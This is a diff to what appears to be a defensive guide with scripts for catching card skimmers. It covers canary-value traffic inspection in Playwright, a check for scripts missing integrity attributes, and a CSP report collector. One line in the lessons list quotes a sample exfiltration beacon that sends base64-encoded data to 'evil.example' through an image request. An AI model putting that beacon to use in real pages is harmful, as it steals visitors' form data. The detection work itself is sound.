@@ -170,13 +170,21 @@ const CANARY = {
   email: 'canary-7f3a9c@your-domain.example',
 };
 
+// Base64 text shifts with the value's position in the encoded string, so build the
+// part that stays constant at each of the three possible byte alignments.
+function base64Fragments(value) {
+  const bytes = Buffer.from(value);
+  return [0, 1, 2].map(pad => {
+    const s = Buffer.concat([Buffer.alloc(pad), bytes]).toString('base64');
+    return s.slice(Math.ceil((pad * 8) / 6), Math.floor(((pad + bytes.length) * 8) / 6));
+  });
+}
+
 function encodings(value) {
-  const b64 = Buffer.from(value).toString('base64');
   return [
     value,
     encodeURIComponent(value),
-    b64,
-    b64.replace(/=+$/, ''),
+    ...base64Fragments(value),
     Buffer.from(value).toString('hex'),
     [...value].reverse().join(''),
   ];
@@ -198,7 +206,15 @@ function inspect(channel, url, payload) {
 const browser = await chromium.launch();
 const page = await browser.newPage();
 
-page.on('request', req => inspect('http', req.url(), req.postData()));
+page.on('request', req => {
+  const body = req.postData();
+  inspect('http', req.url(), body);
+  // Chromium may not expose beacon bodies: report POSTs we can't read
+  const host = new URL(req.url()).host;
+  if (req.method() === 'POST' && !body && !ALLOWED_HOSTS.has(host)) {
+    findings.push({ channel: 'unreadable-post', host, url: req.url() });
+  }
+});
 page.on('websocket', ws => {
   ws.on('framesent', f => inspect('websocket', ws.url(), String(f.payload)));
 });
@@ -228,7 +244,7 @@ console.log('No canary leakage detected');
 A few lessons from running this kind of test in production:
 
 - **Type, don't paste.** Many skimmers attach `keyup` or `input` listeners. `fill()` may not trigger the same event sequence a human does.
-- **Wait longer than feels necessary.** Exfiltration is often deferred to `beforeunload`, batched on a timer, or sent through `navigator.sendBeacon`. Playwright's `request` event captures beacons.
+- **Wait longer than feels necessary.** Exfiltration is often deferred to `beforeunload`, batched on a timer, or sent through `navigator.sendBeacon`. Playwright's `request` event fires for beacons, but in Chromium the body can come back empty, so the script reports any POST to an unlisted host that it can't read. Check those by hand.
 - **Watch image requests.** The oldest trick still works: `new Image().src = 'https://evil.example/p.gif?d=' + btoa(data)`. The URL inspection above covers it.
 - **Accept the limits.** Synthetic tests run from your infrastructure, with your IP ranges, at predictable intervals. Attackers know that. Use synthetic testing as one layer, alongside real-user telemetry from CSP reporting, which we'll get to.
 
@@ -289,7 +305,7 @@ class ScriptCheck(HTMLParser):
             return
         a = dict(attrs)
         src = a.get("src", "")
-        if src.startswith(("https://", "//")):
+        if src.startswith(("https://", "http://", "//")):
             host = src.split("/")[2]
             if "integrity" not in a and host not in EXCEPTIONS:
                 self.violations.append(src)
@@ -374,6 +390,15 @@ def normalize(report):
         "blocked": body.get("blocked-uri") or body.get("blockedURL"),
         "source": body.get("source-file") or body.get("sourceFile"),
     }
+
+# The collector is on another origin, so browsers using report-to send a CORS
+# preflight first. Without these headers they never deliver a report.
+@app.after_request
+def cors(resp):
+    resp.headers["Access-Control-Allow-Origin"] = "*"
+    resp.headers["Access-Control-Allow-Methods"] = "POST"
+    resp.headers["Access-Control-Allow-Headers"] = "Content-Type"
+    return resp
 
 @app.post("/report")
 def report():
